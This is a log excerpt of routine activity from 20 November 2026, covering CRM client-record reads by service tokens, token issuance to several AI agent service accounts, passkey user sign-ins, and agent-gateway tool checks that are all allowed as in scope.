+2026-11-20T06:46:59Z crm-api GET /v2/clients/C-1591 token=svc-ava#tk_b240 src=10.20.5.12 status=200 rows=1 session_client=C-1591
+2026-11-20T06:47:28Z crm-api GET /v2/clients/C-3428 token=svc-ava#tk_80df src=10.20.5.12 status=200 rows=1 session_client=C-3428
+2026-11-20T06:48:59Z agent-gateway PreToolUse tool=fees_lookup agent=ava decision=allow reason='in scope'
+2026-11-20T06:49:54Z crm-api GET /v2/clients/C-4250 token=svc-portal-api#tk_7daf src=10.20.2.10 status=200 rows=1
+2026-11-20T06:51:08Z crm-api GET /v2/clients/C-5499 token=svc-portal-api#tk_bdd7 src=10.20.2.10 status=200 rows=1
+2026-11-20T06:51:49Z crm-api GET /v2/clients/C-4154 token=svc-ava#tk_4d57 src=10.20.5.12 status=200 rows=1 session_client=C-4154
+2026-11-20T06:53:07Z crm-api GET /v2/clients/C-2336 token=svc-portal-api#tk_dc8f src=10.20.2.10 status=200 rows=1
+2026-11-20T07:00:16Z agent-gateway PreToolUse tool=search_statements agent=orbit decision=allow reason='in scope'
+2026-11-20T07:00:29Z crm-api GET /v2/clients/C-5607 token=svc-portal-api#tk_6f17 src=10.20.2.10 status=200 rows=1
+2026-11-20T07:05:06Z idp token_issued client_id=svc-patch grant=client_credentials scope='ops.rw' src=10.20.5.20 asn=internal ua=patch-agent/4.0 ttl=3600
+2026-11-20T07:06:02Z agent-gateway PreToolUse tool=search_statements agent=orbit decision=allow reason='in scope'
+2026-11-20T07:06:03Z idp token_issued client_id=svc-ava grant=client_credentials scope='crm.read.self' src=10.20.5.12 asn=internal ua=ava-agent/2.7 ttl=3600
+2026-11-20T07:06:41Z agent-gateway PreToolUse tool=draft_reply agent=orbit decision=allow reason='in scope'
+2026-11-20T07:09:05Z idp token_issued client_id=svc-orbit grant=client_credentials scope='mail.rw calendar.r' src=10.20.5.11 asn=internal ua=orbit-agent/5.1 ttl=3600
+2026-11-20T07:09:35Z crm-api GET /v2/clients/C-1595 token=svc-portal-api#tk_d4da src=10.20.2.10 status=200 rows=1
+2026-11-20T07:11:09Z idp token_issued client_id=svc-sentry grant=client_credentials scope='siem.rw soar.ask' src=10.20.5.41 asn=internal ua=sentry-agent/3.3 ttl=3600
+2026-11-20T07:11:31Z crm-api GET /v2/clients/C-3454 token=svc-portal-api#tk_e208 src=10.20.2.10 status=200 rows=1
+2026-11-20T07:11:52Z agent-gateway PreToolUse tool=draft_reply agent=orbit decision=allow reason='in scope'
+2026-11-20T07:12:32Z crm-api GET /v2/clients/C-4873 token=svc-portal-api#tk_59b5 src=10.20.2.10 status=200 rows=1
+2026-11-20T07:17:30Z crm-api GET /v2/clients/C-1122 token=svc-portal-api#tk_e067 src=10.20.2.10 status=200 rows=1
+2026-11-20T07:18:20Z crm-api GET /v2/clients/C-1424 token=svc-portal-api#tk_ea82 src=10.20.2.10 status=200 rows=1
+2026-11-20T07:22:50Z idp signin user=meiling.tan src=192.0.2.93 mfa=passkey result=ok
+2026-11-20T07:23:33Z crm-api GET /v2/clients/C-3560 token=svc-ava#tk_7c60 src=10.20.5.12 status=200 rows=1 session_client=C-3560
+2026-11-20T07:26:21Z crm-api GET /v2/clients/C-3339 token=svc-ava#tk_4785 src=10.20.5.12 status=200 rows=1 session_client=C-3339
+2026-11-20T07:31:58Z idp signin user=siti.rahman src=192.0.2.49 mfa=passkey result=ok
+2026-11-20T07:33:41Z crm-api GET /v2/clients/C-2336 token=svc-ava#tk_b5c5 src=10.20.5.12 status=200 rows=1 session_client=C-2336
+2026-11-20T07:34:09Z idp signin user=rajesh.kumar src=192.0.2.34 mfa=passkey result=ok
+2026-11-20T07:34:21Z crm-api GET /v2/clients/C-3970 token=svc-portal-api#tk_f0ef src=10.20.2.10 status=200 rows=1
+2026-11-20T07:38:42Z crm-api GET /v2/clients/C-1332 token=svc-portal-api#tk_b553 src=10.20.2.10 status=200 rows=1
+2026-11-20T07:40:36Z crm-api GET /v2/clients/C-4993 token=svc-portal-api#tk_e016 src=10.20.2.10 status=200 rows=1
+2026-11-20T07:42:27Z idp signin user=siti.rahman src=192.0.2.33 mfa=passkey result=ok
+2026-11-20T07:43:24Z crm-api GET /v2/clients/C-3249 token=svc-ava#tk_6b93 src=10.20.5.12 status=200 rows=1 session_client=C-3249
+2026-11-20T07:47:09Z crm-api GET /v2/clients/C-4950 token=svc-portal-api#tk_d8e3 src=10.20.2.10 status=200 rows=1
+2026-11-20T07:49:18Z crm-api GET /v2/clients/C-4638 token=svc-portal-api#tk_2730 src=10.20.2.10 status=200 rows=1
+2026-11-20T07:50:46Z crm-api GET /v2/clients/C-2928 token=svc-portal-api#tk_e72f src=10.20.2.10 status=200 rows=1
+2026-11-20T07:51:37Z crm-api GET /v2/clients/C-1940 token=svc-portal-api#tk_5ace src=10.20.2.10 status=200 rows=1
+2026-11-20T07:52:06Z agent-gateway PreToolUse tool=search_statements agent=orbit decision=allow reason='in scope'
+2026-11-20T07:53:29Z crm-api GET /v2/clients/C-5689 token=svc-portal-api#tk_28c7 src=10.20.2.10 status=200 rows=1
+2026-11-20T07:53:51Z crm-api GET /v2/clients/C-3909 token=svc-ava#tk_2d7e src=10.20.5.12 status=200 rows=1 session_client=C-3909
+2026-11-20T07:57:36Z crm-api GET /v2/clients/C-3512 token=svc-portal-api#tk_d4ae src=10.20.2.10 status=200 rows=1
+2026-11-20T07:57:46Z crm-api GET /v2/clients/C-3293 token=svc-portal-api#tk_d008 src=10.20.2.10 status=200 rows=1
+2026-11-20T07:58:52Z crm-api GET /v2/clients/C-2156 token=svc-portal-api#tk_5093 src=10.20.2.10 status=200 rows=1
+2026-11-20T08:01:25Z idp token_issued client_id=svc-ava grant=client_credentials scope='crm.read.self' src=10.20.5.12 asn=internal ua=ava-agent/2.7 ttl=3600
+2026-11-20T08:02:53Z crm-api GET /v2/clients/C-2857 token=svc-ava#tk_bd8b src=10.20.5.12 status=200 rows=1 session_client=C-2857
+2026-11-20T08:02:58Z idp signin user=farah.ismail src=192.0.2.45 mfa=passkey result=ok
+2026-11-20T08:03:23Z idp token_issued client_id=svc-patch grant=client_credentials scope='ops.rw' src=10.20.5.20 asn=internal ua=patch-agent/4.0 ttl=3600
+2026-11-20T08:03:57Z crm-api GET /v2/clients/C-1147 token=svc-portal-api#tk_d099 src=10.20.2.10 status=200 rows=1
+2026-11-20T08:06:15Z idp token_issued client_id=svc-sentry grant=client_credentials scope='siem.rw soar.ask' src=10.20.5.41 asn=internal ua=sentry-agent/3.3 ttl=3600
+2026-11-20T08:07:52Z idp token_issued client_id=svc-orbit grant=client_credentials scope='mail.rw calendar.r' src=10.20.5.11 asn=internal ua=orbit-agent/5.1 ttl=3600
+2026-11-20T08:11:13Z crm-api GET /v2/clients/C-1369 token=svc-ava#tk_3da1 src=10.20.5.12 status=200 rows=1 session_client=C-1369
+2026-11-20T08:14:57Z crm-api GET /v2/clients/C-2304 token=svc-portal-api#tk_db6d src=10.20.2.10 status=200 rows=1
+2026-11-20T08:15:32Z crm-api GET /v2/clients/C-1399 token=svc-ava#tk_8b6e src=10.20.5.12 status=200 rows=1 session_client=C-1399
+2026-11-20T08:15:32Z crm-api GET /v2/clients/C-1940 token=svc-portal-api#tk_3f6a src=10.20.2.10 status=200 rows=1
+2026-11-20T08:15:45Z agent-gateway PreToolUse tool=draft_reply agent=orbit decision=allow reason='in scope'
+2026-11-20T08:16:55Z crm-api GET /v2/clients/C-1465 token=svc-ava#tk_9907 src=10.20.5.12 status=200 rows=1 session_client=C-1465
+2026-11-20T08:17:14Z crm-api GET /v2/clients/C-5596 token=svc-portal-api#tk_aed5 src=10.20.2.10 status=200 rows=1
+2026-11-20T08:19:12Z crm-api GET /v2/clients/C-4608 token=svc-ava#tk_8f97 src=10.20.5.12 status=200 rows=1 session_client=C-4608
+2026-11-20T08:19:55Z agent-gateway PreToolUse tool=run_inventory agent=patch decision=allow reason='in scope'
+2026-11-20T08:23:51Z idp signin user=daniel.wong src=192.0.2.35 mfa=passkey result=ok
+2026-11-20T08:29:21Z crm-api GET /v2/clients/C-4000 token=svc-ava#tk_0a74 src=10.20.5.12 status=200 rows=1 session_client=C-4000
+2026-11-20T08:31:03Z idp signin user=siti.rahman src=192.0.2.33 mfa=passkey result=ok
+2026-11-20T08:37:07Z agent-gateway PreToolUse tool=lookup_client agent=ava decision=allow reason='in scope'
+2026-11-20T08:38:39Z crm-api GET /v2/clients/C-1191 token=svc-portal-api#tk_2283 src=10.20.2.10 status=200 rows=1
+2026-11-20T08:40:17Z idp signin user=siti.rahman src=192.0.2.82 mfa=passkey result=ok
+2026-11-20T08:40:30Z crm-api GET /v2/clients/C-4656 token=svc-portal-api#tk_21a8 src=10.20.2.10 status=200 rows=1
+2026-11-20T08:40:53Z agent-gateway PreToolUse tool=triage_update agent=patch decision=allow reason='in scope'
+2026-11-20T08:40:56Z crm-api GET /v2/clients/C-5783 token=svc-portal-api#tk_ff66 src=10.20.2.10 status=200 rows=1
+2026-11-20T08:42:28Z crm-api GET /v2/clients/C-1008 token=svc-portal-api#tk_25c1 src=10.20.2.10 status=200 rows=1
+2026-11-20T08:42:44Z agent-gateway PreToolUse tool=run_inventory agent=patch decision=allow reason='in scope'
+2026-11-20T08:45:26Z agent-gateway PreToolUse tool=fees_lookup agent=ava decision=allow reason='in scope'
+2026-11-20T08:47:18Z crm-api GET /v2/clients/C-2189 token=svc-portal-api#tk_9104 src=10.20.2.10 status=200 rows=1
+2026-11-20T08:47:56Z idp signin user=siti.rahman src=192.0.2.23 mfa=passkey result=ok
+2026-11-20T08:49:53Z crm-api GET /v2/clients/C-2542 token=svc-portal-api#tk_2495 src=10.20.2.10 status=200 rows=1
+2026-11-20T08:51:23Z crm-api GET /v2/clients/C-2768 token=svc-portal-api#tk_875a src=10.20.2.10 status=200 rows=1
+2026-11-20T08:52:50Z idp signin user=daniel.wong src=192.0.2.64 mfa=passkey result=ok
+2026-11-20T08:58:46Z crm-api GET /v2/clients/C-1201 token=svc-ava#tk_3ae9 src=10.20.5.12 status=200 rows=1 session_client=C-1201
+2026-11-20T08:59:21Z idp token_issued client_id=svc-ava grant=client_credentials scope='crm.read.self' src=10.20.5.12 asn=internal ua=ava-agent/2.7 ttl=3600
+2026-11-20T08:59:41Z crm-api GET /v2/clients/C-2245 token=svc-portal-api#tk_d282 src=10.20.2.10 status=200 rows=1
+2026-11-20T09:00:27Z crm-api GET /v2/clients/C-5320 token=svc-portal-api#tk_05a0 src=10.20.2.10 status=200 rows=1
+2026-11-20T09:00:57Z idp token_issued client_id=svc-patch grant=client_credentials scope='ops.rw' src=10.20.5.20 asn=internal ua=patch-agent/4.0 ttl=3600
+2026-11-20T09:02:20Z crm-api GET /v2/clients/C-3603 token=svc-portal-api#tk_be37 src=10.20.2.10 status=200 rows=1
+2026-11-20T09:02:35Z idp token_issued client_id=svc-sentry grant=client_credentials scope='siem.rw soar.ask' src=10.20.5.41 asn=internal ua=sentry-agent/3.3 ttl=3600
+2026-11-20T09:03:43Z crm-api GET /v2/clients/C-3110 token=svc-ava#tk_da26 src=10.20.5.12 status=200 rows=1 session_client=C-3110
+2026-11-20T09:04:34Z idp token_issued client_id=svc-orbit grant=client_credentials scope='mail.rw calendar.r' src=10.20.5.11 asn=internal ua=orbit-agent/5.1 ttl=3600
+2026-11-20T09:07:33Z agent-gateway PreToolUse tool=search_statements agent=orbit decision=allow reason='in scope'
+2026-11-20T09:08:05Z crm-api GET /v2/clients/C-3371 token=svc-portal-api#tk_a770 src=10.20.2.10 status=200 rows=1
+2026-11-20T09:09:56Z agent-gateway PreToolUse tool=search_statements agent=orbit decision=allow reason='in scope'
+2026-11-20T09:16:11Z crm-api GET /v2/clients/C-3892 token=svc-portal-api#tk_c22f src=10.20.2.10 status=200 rows=1
+2026-11-20T09:16:53Z agent-gateway PreToolUse tool=search_statements agent=orbit decision=allow reason='in scope'
+2026-11-20T09:17:01Z crm-api GET /v2/clients/C-2445 token=svc-ava#tk_6e68 src=10.20.5.12 status=200 rows=1 session_client=C-2445
+2026-11-20T09:18:06Z crm-api GET /v2/clients/C-5397 token=svc-portal-api#tk_f08f src=10.20.2.10 status=200 rows=1
+2026-11-20T09:18:58Z agent-gateway PreToolUse tool=search_statements agent=orbit decision=allow reason='in scope'
+2026-11-20T09:22:44Z crm-api GET /v2/clients/C-1707 token=svc-portal-api#tk_f57c src=10.20.2.10 status=200 rows=1
+2026-11-20T09:23:08Z agent-gateway PreToolUse tool=fees_lookup agent=ava decision=allow reason='in scope'
+2026-11-20T09:23:27Z agent-gateway PreToolUse tool=search_statements agent=orbit decision=allow reason='in scope'
+2026-11-20T09:27:31Z agent-gateway PreToolUse tool=search_statements agent=orbit decision=allow reason='in scope'
+2026-11-20T09:29:20Z idp signin user=farah.ismail src=192.0.2.65 mfa=passkey result=ok
+2026-11-20T09:29:44Z agent-gateway PreToolUse tool=draft_reply agent=orbit decision=allow reason='in scope'
+2026-11-20T09:34:21Z crm-api GET /v2/clients/C-5499 token=svc-ava#tk_08e1 src=10.20.5.12 status=200 rows=1 session_client=C-5499
+2026-11-20T09:34:25Z agent-gateway PreToolUse tool=triage_update agent=patch decision=allow reason='in scope'
+2026-11-20T09:35:30Z crm-api GET /v2/clients/C-2245 token=svc-ava#tk_58ee src=10.20.5.12 status=200 rows=1 session_client=C-2245
+2026-11-20T09:36:23Z agent-gateway PreToolUse tool=draft_reply agent=orbit decision=allow reason='in scope'
+2026-11-20T09:40:24Z crm-api GET /v2/clients/C-3916 token=svc-portal-api#tk_807b src=10.20.2.10 status=200 rows=1
+2026-11-20T09:41:27Z crm-api GET /v2/clients/C-2180 token=svc-portal-api#tk_2a16 src=10.20.2.10 status=200 rows=1
+2026-11-20T09:41:27Z crm-api GET /v2/clients/C-3862 token=svc-portal-api#tk_0824 src=10.20.2.10 status=200 rows=1
+2026-11-20T09:44:38Z crm-api GET /v2/clients/C-3715 token=svc-portal-api#tk_0110 src=10.20.2.10 status=200 rows=1
+2026-11-20T09:45:28Z agent-gateway PreToolUse tool=search_statements agent=orbit decision=allow reason='in scope'
+2026-11-20T09:46:39Z idp signin user=siti.rahman src=192.0.2.36 mfa=passkey result=ok
+2026-11-20T09:47:02Z agent-gateway PreToolUse tool=run_inventory agent=patch decision=allow reason='in scope'
+2026-11-20T09:52:11Z crm-api GET /v2/clients/C-1008 token=svc-portal-api#tk_73de src=10.20.2.10 status=200 rows=1
+2026-11-20T09:53:56Z crm-api GET /v2/clients/C-1686 token=svc-ava#tk_419c src=10.20.5.12 status=200 rows=1 session_client=C-1686
+2026-11-20T09:54:30Z crm-api GET /v2/clients/C-3761 token=svc-portal-api#tk_ef2f src=10.20.2.10 status=200 rows=1
+2026-11-20T09:55:17Z agent-gateway PreToolUse tool=draft_reply agent=orbit decision=allow reason='in scope'
+2026-11-20T09:55:59Z idp token_issued client_id=svc-patch grant=client_credentials scope='ops.rw' src=10.20.5.20 asn=internal ua=patch-agent/4.0 ttl=3600
+2026-11-20T09:56:23Z idp token_issued client_id=svc-ava grant=client_credentials scope='crm.read.self' src=10.20.5.12 asn=internal ua=ava-agent/2.7 ttl=3600
+2026-11-20T09:58:02Z crm-api GET /v2/clients/C-5273 token=svc-ava#tk_e7e4 src=10.20.5.12 status=200 rows=1 session_client=C-5273
+2026-11-20T09:58:46Z idp token_issued client_id=svc-sentry grant=client_credentials scope='siem.rw soar.ask' src=10.20.5.41 asn=internal ua=sentry-agent/3.3 ttl=3600
+2026-11-20T10:00:52Z crm-api GET /v2/clients/C-1025 token=svc-portal-api#tk_12ec src=10.20.2.10 status=200 rows=1
+2026-11-20T10:01:26Z crm-api GET /v2/clients/C-3906 token=svc-ava#tk_00b6 src=10.20.5.12 status=200 rows=1 session_client=C-3906
+2026-11-20T10:03:20Z crm-api GET /v2/clients/C-3526 token=svc-portal-api#tk_6e16 src=10.20.2.10 status=200 rows=1
+2026-11-20T10:03:28Z idp token_issued client_id=svc-orbit grant=client_credentials scope='mail.rw calendar.r' src=10.20.5.11 asn=internal ua=orbit-agent/5.1 ttl=3600
+2026-11-20T10:07:44Z agent-gateway PreToolUse tool=triage_update agent=patch decision=allow reason='in scope'
+2026-11-20T10:07:56Z crm-api GET /v2/clients/C-3469 token=svc-portal-api#tk_66fd src=10.20.2.10 status=200 rows=1
+2026-11-20T10:08:09Z crm-api GET /v2/clients/C-5374 token=svc-portal-api#tk_ca9e src=10.20.2.10 status=200 rows=1
+2026-11-20T10:08:09Z crm-api GET /v2/clients/C-3067 token=svc-portal-api#tk_82e4 src=10.20.2.10 status=200 rows=1
+2026-11-20T10:08:19Z agent-gateway PreToolUse tool=search_statements agent=orbit decision=allow reason='in scope'
+2026-11-20T10:10:11Z crm-api GET /v2/clients/C-5639 token=svc-portal-api#tk_f6b7 src=10.20.2.10 status=200 rows=1
+2026-11-20T10:16:43Z crm-api GET /v2/clients/C-2262 token=svc-portal-api#tk_b238 src=10.20.2.10 status=200 rows=1
+2026-11-20T10:18:23Z idp signin user=siti.rahman src=192.0.2.103 mfa=passkey result=ok
+2026-11-20T10:18:33Z crm-api GET /v2/clients/C-4682 token=svc-portal-api#tk_9f82 src=10.20.2.10 status=200 rows=1
+2026-11-20T10:20:21Z crm-api GET /v2/clients/C-2764 token=svc-portal-api#tk_eefb src=10.20.2.10 status=200 rows=1
+2026-11-20T10:21:42Z crm-api GET /v2/clients/C-5634 token=svc-portal-api#tk_b387 src=10.20.2.10 status=200 rows=1
+2026-11-20T10:22:07Z crm-api GET /v2/clients/C-1912 token=svc-portal-api#tk_2683 src=10.20.2.10 status=200 rows=1
+2026-11-20T10:22:07Z agent-gateway PreToolUse tool=search_statements agent=orbit decision=allow reason='in scope'
+2026-11-20T10:23:24Z crm-api GET /v2/clients/C-3830 token=svc-ava#tk_8552 src=10.20.5.12 status=200 rows=1 session_client=C-3830
+2026-11-20T10:24:40Z crm-api GET /v2/clients/C-3104 token=svc-portal-api#tk_5a0f src=10.20.2.10 status=200 rows=1
+2026-11-20T10:30:21Z crm-api GET /v2/clients/C-4690 token=svc-portal-api#tk_24b7 src=10.20.2.10 status=200 rows=1
+2026-11-20T10:31:49Z agent-gateway PreToolUse tool=search_statements agent=orbit decision=allow reason='in scope'
+2026-11-20T10:34:34Z crm-api GET /v2/clients/C-2007 token=svc-portal-api#tk_aeae src=10.20.2.10 status=200 rows=1
+2026-11-20T10:35:43Z crm-api GET /v2/clients/C-1199 token=svc-ava#tk_0353 src=10.20.5.12 status=200 rows=1 session_client=C-1199
+2026-11-20T10:38:13Z crm-api GET /v2/clients/C-3526 token=svc-ava#tk_3d4b src=10.20.5.12 status=200 rows=1 session_client=C-3526
+2026-11-20T10:39:15Z idp signin user=farah.ismail src=192.0.2.91 mfa=passkey result=ok
+2026-11-20T10:41:36Z crm-api GET /v2/clients/C-5353 token=svc-portal-api#tk_d3c9 src=10.20.2.10 status=200 rows=1
+2026-11-20T10:42:15Z crm-api GET /v2/clients/C-1972 token=svc-portal-api#tk_f3ef src=10.20.2.10 status=200 rows=1
+2026-11-20T10:42:44Z crm-api GET /v2/clients/C-3950 token=svc-portal-api#tk_ddf4 src=10.20.2.10 status=200 rows=1
+2026-11-20T10:42:50Z crm-api GET /v2/clients/C-5563 token=svc-portal-api#tk_e5ed src=10.20.2.10 status=200 rows=1
+2026-11-20T10:43:05Z agent-gateway PreToolUse tool=calendar_lookup agent=orbit decision=allow reason='in scope'
+2026-11-20T10:44:23Z agent-gateway PreToolUse tool=calendar_lookup agent=orbit decision=allow reason='in scope'
+2026-11-20T10:45:08Z crm-api GET /v2/clients/C-1471 token=svc-ava#tk_ecd0 src=10.20.5.12 status=200 rows=1 session_client=C-1471
+2026-11-20T10:50:39Z crm-api GET /v2/clients/C-2929 token=svc-portal-api#tk_b904 src=10.20.2.10 status=200 rows=1
+2026-11-20T10:51:51Z crm-api GET /v2/clients/C-3736 token=svc-ava#tk_495b src=10.20.5.12 status=200 rows=1 session_client=C-3736
+2026-11-20T10:52:51Z agent-gateway PreToolUse tool=search_statements agent=orbit decision=allow reason='in scope'
+2026-11-20T10:53:07Z idp token_issued client_id=svc-patch grant=client_credentials scope='ops.rw' src=10.20.5.20 asn=internal ua=patch-agent/4.0 ttl=3600
+2026-11-20T10:54:31Z crm-api GET /v2/clients/C-1950 token=svc-portal-api#tk_3445 src=10.20.2.10 status=200 rows=1
+2026-11-20T10:54:40Z agent-gateway PreToolUse tool=draft_reply agent=orbit decision=allow reason='in scope'
+2026-11-20T10:55:00Z idp token_issued client_id=svc-ava grant=client_credentials scope='crm.read.self' src=10.20.5.12 asn=internal ua=ava-agent/2.7 ttl=3600
+2026-11-20T10:56:21Z idp token_issued client_id=svc-sentry grant=client_credentials scope='siem.rw soar.ask' src=10.20.5.41 asn=internal ua=sentry-agent/3.3 ttl=3600
+2026-11-20T10:59:04Z idp token_issued client_id=svc-orbit grant=client_credentials scope='mail.rw calendar.r' src=10.20.5.11 asn=internal ua=orbit-agent/5.1 ttl=3600
+2026-11-20T11:00:44Z agent-gateway PreToolUse tool=search_statements agent=orbit decision=allow reason='in scope'
+2026-11-20T11:00:57Z crm-api GET /v2/clients/C-1863 token=svc-portal-api#tk_6f86 src=10.20.2.10 status=200 rows=1
+2026-11-20T11:01:38Z crm-api GET /v2/clients/C-4608 token=svc-portal-api#tk_0ad8 src=10.20.2.10 status=200 rows=1
+2026-11-20T11:11:04Z crm-api GET /v2/clients/C-1471 token=svc-portal-api#tk_616a src=10.20.2.10 status=200 rows=1
+2026-11-20T11:12:16Z crm-api GET /v2/clients/C-3670 token=svc-portal-api#tk_e811 src=10.20.2.10 status=200 rows=1
+2026-11-20T11:13:48Z crm-api GET /v2/clients/C-3853 token=svc-portal-api#tk_0b4d src=10.20.2.10 status=200 rows=1
+2026-11-20T11:13:58Z crm-api GET /v2/clients/C-5047 token=svc-ava#tk_f3c7 src=10.20.5.12 status=200 rows=1 session_client=C-5047
+2026-11-20T11:15:59Z crm-api GET /v2/clients/C-3196 token=svc-ava#tk_2d6a src=10.20.5.12 status=200 rows=1 session_client=C-3196
+2026-11-20T11:17:45Z crm-api GET /v2/clients/C-3196 token=svc-portal-api#tk_c0f1 src=10.20.2.10 status=200 rows=1
+2026-11-20T11:19:51Z crm-api GET /v2/clients/C-3480 token=svc-portal-api#tk_9194 src=10.20.2.10 status=200 rows=1
+2026-11-20T11:20:18Z agent-gateway PreToolUse tool=run_inventory agent=patch decision=allow reason='in scope'
+2026-11-20T11:21:05Z crm-api GET /v2/clients/C-4748 token=svc-portal-api#tk_2209 src=10.20.2.10 status=200 rows=1
+2026-11-20T11:21:57Z crm-api GET /v2/clients/C-2306 token=svc-portal-api#tk_8f03 src=10.20.2.10 status=200 rows=1
+2026-11-20T11:23:27Z crm-api GET /v2/clients/C-5047 token=svc-portal-api#tk_a738 src=10.20.2.10 status=200 rows=1
+2026-11-20T11:23:32Z idp signin user=daniel.wong src=192.0.2.104 mfa=passkey result=ok
+2026-11-20T11:28:42Z crm-api GET /v2/clients/C-4379 token=svc-portal-api#tk_61e4 src=10.20.2.10 status=200 rows=1
+2026-11-20T11:33:19Z crm-api GET /v2/clients/C-4568 token=svc-portal-api#tk_bff8 src=10.20.2.10 status=200 rows=1
+2026-11-20T11:34:40Z agent-gateway PreToolUse tool=triage_update agent=patch decision=allow reason='in scope'
+2026-11-20T11:37:02Z crm-api GET /v2/clients/C-2262 token=svc-portal-api#tk_f6b5 src=10.20.2.10 status=200 rows=1
+2026-11-20T11:37:16Z crm-api GET /v2/clients/C-2723 token=svc-portal-api#tk_6e8a src=10.20.2.10 status=200 rows=1
+2026-11-20T11:41:11Z crm-api GET /v2/clients/C-1307 token=svc-portal-api#tk_dd7d src=10.20.2.10 status=200 rows=1
+2026-11-20T11:43:21Z idp signin user=siti.rahman src=192.0.2.54 mfa=passkey result=ok
+2026-11-20T11:46:13Z crm-api GET /v2/clients/C-1476 token=svc-portal-api#tk_3a52 src=10.20.2.10 status=200 rows=1
+2026-11-20T11:47:02Z crm-api GET /v2/clients/C-3550 token=svc-portal-api#tk_7eac src=10.20.2.10 status=200 rows=1
+2026-11-20T11:47:21Z agent-gateway PreToolUse tool=fees_lookup agent=ava decision=allow reason='in scope'
+2026-11-20T11:49:06Z idp token_issued client_id=svc-patch grant=client_credentials scope='ops.rw' src=10.20.5.20 asn=internal ua=patch-agent/4.0 ttl=3600
+2026-11-20T11:49:59Z agent-gateway PreToolUse tool=draft_reply agent=orbit decision=allow reason='in scope'
+2026-11-20T11:50:12Z crm-api GET /v2/clients/C-5148 token=svc-portal-api#tk_05e3 src=10.20.2.10 status=200 rows=1
+2026-11-20T11:51:12Z crm-api GET /v2/clients/C-3455 token=svc-portal-api#tk_8f0e src=10.20.2.10 status=200 rows=1
+2026-11-20T11:51:57Z idp token_issued client_id=svc-ava grant=client_credentials scope='crm.read.self' src=10.20.5.12 asn=internal ua=ava-agent/2.7 ttl=3600
+2026-11-20T11:52:21Z crm-api GET /v2/clients/C-1020 token=svc-ava#tk_6b4a src=10.20.5.12 status=200 rows=1 session_client=C-1020
+2026-11-20T11:52:25Z crm-api GET /v2/clients/C-2133 token=svc-ava#tk_75ce src=10.20.5.12 status=200 rows=1 session_client=C-2133
+2026-11-20T11:52:38Z idp signin user=rajesh.kumar src=192.0.2.46 mfa=passkey result=ok
+2026-11-20T11:54:52Z idp token_issued client_id=svc-sentry grant=client_credentials scope='siem.rw soar.ask' src=10.20.5.41 asn=internal ua=sentry-agent/3.3 ttl=3600
+2026-11-20T11:56:37Z idp token_issued client_id=svc-orbit grant=client_credentials scope='mail.rw calendar.r' src=10.20.5.11 asn=internal ua=orbit-agent/5.1 ttl=3600
+2026-11-20T11:56:58Z agent-gateway PreToolUse tool=fees_lookup agent=ava decision=allow reason='in scope'
+2026-11-20T11:57:18Z agent-gateway PreToolUse tool=fees_lookup agent=ava decision=allow reason='in scope'
+2026-11-20T11:58:53Z crm-api GET /v2/clients/C-4867 token=svc-portal-api#tk_6684 src=10.20.2.10 status=200 rows=1
+2026-11-20T12:04:37Z idp signin user=siti.rahman src=192.0.2.103 mfa=passkey result=ok
+2026-11-20T12:06:33Z crm-api GET /v2/clients/C-4653 token=svc-portal-api#tk_0804 src=10.20.2.10 status=200 rows=1
+2026-11-20T12:07:19Z crm-api GET /v2/clients/C-3371 token=svc-portal-api#tk_4aae src=10.20.2.10 status=200 rows=1
+2026-11-20T12:13:23Z agent-gateway PreToolUse tool=triage_update agent=patch decision=allow reason='in scope'
+2026-11-20T12:13:42Z idp signin user=daniel.wong src=192.0.2.71 mfa=passkey result=ok
+2026-11-20T12:17:00Z crm-api GET /v2/clients/C-5733 token=svc-portal-api#tk_075b src=10.20.2.10 status=200 rows=1
+2026-11-20T12:17:11Z crm-api GET /v2/clients/C-4231 token=svc-portal-api#tk_cfb0 src=10.20.2.10 status=200 rows=1
+2026-11-20T12:20:42Z agent-gateway PreToolUse tool=fees_lookup agent=ava decision=allow reason='in scope'
+2026-11-20T12:25:05Z agent-gateway PreToolUse tool=triage_update agent=patch decision=allow reason='in scope'
+2026-11-20T12:27:07Z crm-api GET /v2/clients/C-2931 token=svc-portal-api#tk_9fab src=10.20.2.10 status=200 rows=1
+2026-11-20T12:27:46Z agent-gateway PreToolUse tool=calendar_lookup agent=orbit decision=allow reason='in scope'
+2026-11-20T12:28:22Z idp signin user=daniel.wong src=192.0.2.85 mfa=passkey result=ok
+2026-11-20T12:32:03Z crm-api GET /v2/clients/C-3308 token=svc-portal-api#tk_4e66 src=10.20.2.10 status=200 rows=1
+2026-11-20T12:32:48Z idp signin user=farah.ismail src=192.0.2.104 mfa=passkey result=ok
+2026-11-20T12:34:13Z crm-api GET /v2/clients/C-2102 token=svc-portal-api#tk_44f5 src=10.20.2.10 status=200 rows=1
+2026-11-20T12:36:43Z agent-gateway PreToolUse tool=run_inventory agent=patch decision=allow reason='in scope'
+2026-11-20T12:37:18Z crm-api GET /v2/clients/C-1494 token=svc-portal-api#tk_0242 src=10.20.2.10 status=200 rows=1
+2026-11-20T12:39:11Z crm-api GET /v2/clients/C-2778 token=svc-portal-api#tk_d55b src=10.20.2.10 status=200 rows=1
+2026-11-20T12:39:21Z crm-api GET /v2/clients/C-4656 token=svc-portal-api#tk_3332 src=10.20.2.10 status=200 rows=1
+2026-11-20T12:41:27Z agent-gateway PreToolUse tool=draft_reply agent=orbit decision=allow reason='in scope'
+2026-11-20T12:45:31Z idp token_issued client_id=svc-patch grant=client_credentials scope='ops.rw' src=10.20.5.20 asn=internal ua=patch-agent/4.0 ttl=3600
+2026-11-20T12:45:31Z crm-api GET /v2/clients/C-3736 token=svc-portal-api#tk_2ef0 src=10.20.2.10 status=200 rows=1
+2026-11-20T12:47:28Z crm-api GET /v2/clients/C-2923 token=svc-ava#tk_85e8 src=10.20.5.12 status=200 rows=1 session_client=C-2923
+2026-11-20T12:49:42Z idp token_issued client_id=svc-ava grant=client_credentials scope='crm.read.self' src=10.20.5.12 asn=internal ua=ava-agent/2.7 ttl=3600
+2026-11-20T12:52:30Z idp token_issued client_id=svc-sentry grant=client_credentials scope='siem.rw soar.ask' src=10.20.5.41 asn=internal ua=sentry-agent/3.3 ttl=3600
+2026-11-20T12:53:27Z agent-gateway PreToolUse tool=lookup_client agent=ava decision=allow reason='in scope'
+2026-11-20T12:53:39Z agent-gateway PreToolUse tool=search_statements agent=orbit decision=allow reason='in scope'
+2026-11-20T12:54:11Z agent-gateway PreToolUse tool=lookup_client agent=ava decision=allow reason='in scope'
+2026-11-20T12:55:14Z idp token_issued client_id=svc-orbit grant=client_credentials scope='mail.rw calendar.r' src=10.20.5.11 asn=internal ua=orbit-agent/5.1 ttl=3600
